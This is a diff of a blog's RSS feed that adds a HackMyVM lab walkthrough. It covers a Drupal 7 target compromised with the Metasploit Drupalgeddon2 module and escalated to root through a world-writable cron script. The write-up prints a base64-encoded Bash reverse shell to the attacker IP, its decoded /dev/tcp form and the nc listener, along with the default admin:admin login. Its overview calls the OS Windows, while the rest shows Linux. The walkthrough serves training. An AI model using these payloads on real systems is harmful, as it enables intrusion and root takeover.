@@ -1,72 +1,173 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Metasploit on Null Blog</title>
     <link>https://nvru.github.io/tags/metasploit/</link>
     <description>Recent content in Metasploit on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Sat, 14 Nov 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/metasploit/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Sat, 14 Nov 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/metasploit/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Chinese - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/chinese/</link>
       <pubDate>Sat, 14 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/chinese/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;HackMyVm&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Windows&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;192.168.155.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;192.168.155.52&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the exposed services, gain initial access by abusing a vulnerable Drupal 7 installation with Drupalgeddon2, and escalate privileges by modifying a root-owned script executed periodically by cron.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 192.168.155.52 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp    open  ssh     syn-ack OpenSSH 6.7p1 Debian 5+deb8u4 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-hostkey:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   1024 64:cb:cb:c4:71:64:07:91:29:a7:81:da:00:ca:cd:7d (DSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   2048 99:20:30:59:a7:03:9e:fa:9d:12:bb:39:64:54:0a:0b (RSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 6a:c9:ba:44:fc:d2:d5:b0:27:bf:f8:71:3b:23:2a:38 (ECDSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  256 cb:2c:93:2b:30:d2:03:25:f0:6b:84:c2:de:12:8d:09 (ED25519)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp    open  http    syn-ack Apache httpd 2.4.10 ((Debian))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Welcome to 192.168.226.134 | 192.168.226.134
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-robots.txt: 36 disallowed entries
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /includes/ /misc/ /modules/ /profiles/ /scripts/
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /themes/ /CHANGELOG.txt /cron.php /INSTALL.mysql.txt
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /INSTALL.pgsql.txt /INSTALL.sqlite.txt /install.php /INSTALL.txt
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /LICENSE.txt /MAINTAINERS.txt /update.php /UPGRADE.txt /xmlrpc.php
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /admin/ /comment/reply/ /filter/tips/ /node/add/ /search/
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /user/register/ /user/password/ /user/login/ /user/logout/ /?q=admin/
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /?q=comment/reply/ /?q=filter/tips/ /?q=node/add/ /?q=search/
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_/?q=user/password/ /?q=user/register/ /?q=user/login/ /?q=user/logout/
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD POST OPTIONS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-favicon: Unknown favicon MD5: CF2445DCB53A031C02F9B57E2199BC03
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Apache/2.4.10 (Debian)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-generator: Drupal 7 (http://drupal.org)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;111/tcp   open  rpcbind syn-ack 2-4 (RPC #100000)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| rpcinfo:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   program version    port/proto  service
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100000  2,3,4        111/tcp   rpcbind
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100000  2,3,4        111/udp   rpcbind
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100000  3,4          111/tcp6  rpcbind
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100000  3,4          111/udp6  rpcbind
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100024  1          34491/udp6  status
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100024  1          35965/tcp6  status
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100024  1          52659/tcp   status
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  100024  1          56479/udp   status
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;52659/tcp open  status  syn-ack 1 (RPC #100024)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The target exposed three services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Chinese machine (Easy Linux).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform</strong>: <code>HackMyVm</code></li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>OS</strong>: <code>Windows</code></li>
+<li><strong>Attacker IP:</strong> <code>192.168.155.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>192.168.155.52</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify the exposed services, gain initial access by abusing a vulnerable Drupal 7 installation with Drupalgeddon2, and escalate privileges by modifying a root-owned script executed periodically by cron.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 192.168.155.52 -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp    open  ssh     syn-ack OpenSSH 6.7p1 Debian 5+deb8u4 (protocol 2.0)
+</span></span><span style="display:flex;"><span>| ssh-hostkey:
+</span></span><span style="display:flex;"><span>|   1024 64:cb:cb:c4:71:64:07:91:29:a7:81:da:00:ca:cd:7d (DSA)
+</span></span><span style="display:flex;"><span>|   2048 99:20:30:59:a7:03:9e:fa:9d:12:bb:39:64:54:0a:0b (RSA)
+</span></span><span style="display:flex;"><span>|   256 6a:c9:ba:44:fc:d2:d5:b0:27:bf:f8:71:3b:23:2a:38 (ECDSA)
+</span></span><span style="display:flex;"><span>|_  256 cb:2c:93:2b:30:d2:03:25:f0:6b:84:c2:de:12:8d:09 (ED25519)
+</span></span><span style="display:flex;"><span>80/tcp    open  http    syn-ack Apache httpd 2.4.10 ((Debian))
+</span></span><span style="display:flex;"><span>|_http-title: Welcome to 192.168.226.134 | 192.168.226.134
+</span></span><span style="display:flex;"><span>| http-robots.txt: 36 disallowed entries
+</span></span><span style="display:flex;"><span>| /includes/ /misc/ /modules/ /profiles/ /scripts/
+</span></span><span style="display:flex;"><span>| /themes/ /CHANGELOG.txt /cron.php /INSTALL.mysql.txt
+</span></span><span style="display:flex;"><span>| /INSTALL.pgsql.txt /INSTALL.sqlite.txt /install.php /INSTALL.txt
+</span></span><span style="display:flex;"><span>| /LICENSE.txt /MAINTAINERS.txt /update.php /UPGRADE.txt /xmlrpc.php
+</span></span><span style="display:flex;"><span>| /admin/ /comment/reply/ /filter/tips/ /node/add/ /search/
+</span></span><span style="display:flex;"><span>| /user/register/ /user/password/ /user/login/ /user/logout/ /?q=admin/
+</span></span><span style="display:flex;"><span>| /?q=comment/reply/ /?q=filter/tips/ /?q=node/add/ /?q=search/
+</span></span><span style="display:flex;"><span>|_/?q=user/password/ /?q=user/register/ /?q=user/login/ /?q=user/logout/
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET HEAD POST OPTIONS
+</span></span><span style="display:flex;"><span>|_http-favicon: Unknown favicon MD5: CF2445DCB53A031C02F9B57E2199BC03
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.10 (Debian)
+</span></span><span style="display:flex;"><span>|_http-generator: Drupal 7 (http://drupal.org)
+</span></span><span style="display:flex;"><span>111/tcp   open  rpcbind syn-ack 2-4 (RPC #100000)
+</span></span><span style="display:flex;"><span>| rpcinfo:
+</span></span><span style="display:flex;"><span>|   program version    port/proto  service
+</span></span><span style="display:flex;"><span>|   100000  2,3,4        111/tcp   rpcbind
+</span></span><span style="display:flex;"><span>|   100000  2,3,4        111/udp   rpcbind
+</span></span><span style="display:flex;"><span>|   100000  3,4          111/tcp6  rpcbind
+</span></span><span style="display:flex;"><span>|   100000  3,4          111/udp6  rpcbind
+</span></span><span style="display:flex;"><span>|   100024  1          34491/udp6  status
+</span></span><span style="display:flex;"><span>|   100024  1          35965/tcp6  status
+</span></span><span style="display:flex;"><span>|   100024  1          52659/tcp   status
+</span></span><span style="display:flex;"><span>|_  100024  1          56479/udp   status
+</span></span><span style="display:flex;"><span>52659/tcp open  status  syn-ack 1 (RPC #100024)
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span></code></pre></div><p>The target exposed three services:</p>
+<ul>
+<li><strong>22</strong> - SSH</li>
+<li><strong>80</strong> - Apache HTTP Server (Drupal 7)</li>
+<li><strong>111</strong> - rpcbind, with a related <code>status</code> service on port <strong>52659</strong></li>
+</ul>
+<p>The web application immediately stood out as the primary attack surface.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing to port <strong>80</strong> revealed a default Drupal installation.</p>
+<p>Nmap identified the CMS as <strong>Drupal 7</strong>, which is heavily outdated. The latest Drupal release at the time of testing was version 11, so this version was a strong candidate for known vulnerabilities.</p>
+<p><img alt="Drupal login" loading="lazy" src="/images/hmv/chinese/http.png"></p>
+<p>The <code>robots.txt</code> file also exposed the standard Drupal paths, including:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/admin/
+</span></span><span style="display:flex;"><span>/user/login/
+</span></span><span style="display:flex;"><span>/user/register/
+</span></span><span style="display:flex;"><span>/user/password/
+</span></span><span style="display:flex;"><span>/xmlrpc.php
+</span></span><span style="display:flex;"><span>/update.php
+</span></span></code></pre></div><p>Because the login page was available, I first tried a few common credential pairs manually. Starting with the classic <code>admin:admin</code> combination, the login succeeded on the first attempt.</p>
+<p><img alt="Drupal admin" loading="lazy" src="/images/hmv/chinese/admin.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="drupalgeddon2">Drupalgeddon2</h3>
+<p>With valid administrator access and the Drupal version disclosed, I searched for a public exploit. The Metasploit module for <strong>Drupalgeddon2</strong> was available and matched the target.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>msfconsole
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>use exploit/unix/webapp/drupal_drupalgeddon2
+</span></span><span style="display:flex;"><span>set RHOSTS 192.168.155.52
+</span></span><span style="display:flex;"><span>set LHOST 192.168.155.142
+</span></span><span style="display:flex;"><span>set LPORT 4444
+</span></span><span style="display:flex;"><span>run
+</span></span></code></pre></div><p>The module confirmed that the target was vulnerable and returned a Meterpreter session.</p>
+<p><img alt="Metasploit Drupalgeddon2" loading="lazy" src="/images/hmv/chinese/shell.png"></p>
+<p>Dropping into a system shell provided code execution as <strong>www-data</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shell
+</span></span><span style="display:flex;"><span>whoami
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>www-data
+</span></span></code></pre></div><hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data-enumeration">www-data Enumeration</h3>
+<p>The first checks were for the usual privilege escalation paths.</p>
+<p>Checking <code>sudo</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>A password was requested and none was available.</p>
+<p><img alt="No sudo" loading="lazy" src="/images/hmv/chinese/no_sudo.png"></p>
+<p>I also checked whether <code>doas</code> was installed as an alternative.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>which doas
+</span></span><span style="display:flex;"><span>echo $PATH | tr <span style="color:#e6db74">&#34;:&#34;</span> <span style="color:#e6db74">&#34;\n&#34;</span>
+</span></span></code></pre></div><p><img alt="No doas" loading="lazy" src="/images/hmv/chinese/no_doas.png"></p>
+<p>Neither <code>sudo</code> nor <code>doas</code> provided a path forward, so I continued with local enumeration.</p>
+<h3 id="user-enumeration">User Enumeration</h3>
+<p>Listing the system accounts revealed one non-default user named <code>a</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root:x:0:0:root:/root:/bin/bash
+</span></span><span style="display:flex;"><span>speech-dispatcher:x:110:29:Speech Dispatcher,,,:/var/run/speech-dispatcher:/bin/sh
+</span></span><span style="display:flex;"><span>a:x:1000:1000:a,,,:/home/a:/bin/bash
+</span></span></code></pre></div><p><img alt="Users" loading="lazy" src="/images/hmv/chinese/a_user.png"></p>
+<p>The home directory of <code>a</code> contained several directories with unusual names that rendered as question marks, likely due to non-ASCII characters.</p>
+<p><img alt="User a home" loading="lazy" src="/images/hmv/chinese/a_home.png"></p>
+<p>Nothing in the home directory provided a direct escalation path, so I moved on to the rest of the filesystem.</p>
+<hr>
+<h3 id="opttasksh">/opt/task.sh</h3>
+<p>Enumerating <code>/opt</code> revealed a script named <code>task.sh</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat task.sh
+</span></span><span style="display:flex;"><span>ls -la
+</span></span></code></pre></div><p><img alt="Task script" loading="lazy" src="/images/hmv/chinese/task.png"></p>
+<p>The script was owned by <strong>root</strong> and was executable by everyone. Even more importantly, the permissions were <code>777</code>, meaning it was writable by any user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>-rwxrwxrwx 1 root root 12 Sep 13 10:44 task.sh
+</span></span></code></pre></div><p>Checking <code>/etc/crontab</code> showed that root executed this script on a recurring schedule.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/crontab
+</span></span></code></pre></div><p><img alt="Root crontab" loading="lazy" src="/images/hmv/chinese/crontab.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>* * * * * root /opt/task.sh
+</span></span></code></pre></div><p>Because the script was world-writable, any modification would be executed as <strong>root</strong> the next time cron ran the job.</p>
+<hr>
+<h3 id="modifying-the-cron-script">Modifying the Cron Script</h3>
+<p>I replaced the contents of <code>task.sh</code> with a base64-encoded Bash reverse shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>printf KGJhc2ggPiYgL2Rldi90Y3AvMTkyLjE2OC4xNTUuMTQyLzM4MSAwPiYxKQ<span style="color:#f92672">==</span> | base64 -d | bash
+</span></span></code></pre></div><p>The encoded payload decodes to:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#f92672">(</span>bash &gt;&amp; /dev/tcp/192.168.155.142/381 0&gt;&amp;1<span style="color:#f92672">)</span>
+</span></span></code></pre></div><p><img alt="Reverse shell payload" loading="lazy" src="/images/hmv/chinese/rev_shell_code.png"></p>
+<p>On the attacker machine, I started a listener on the same port.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nc -lvnp <span style="color:#ae81ff">381</span>
+</span></span></code></pre></div><p>Once cron executed the modified script as root, the reverse shell connected back.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/chinese/root_shell.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>whoami
+</span></span><span style="display:flex;"><span>root
+</span></span></code></pre></div><p>Root access was obtained.</p>
+<hr>
+<h2 id="cleanup">Cleanup</h2>
+<p>Since the cron job continues to run, the modified <code>task.sh</code> was restored to its original contents to avoid leaving a persistent backdoor.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash
+</span></span></span></code></pre></div><hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Drupal:
+</span></span><span style="display:flex;"><span>    admin:admin
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:CHINESE{web_low_privilege_success}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:flag{You win!}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
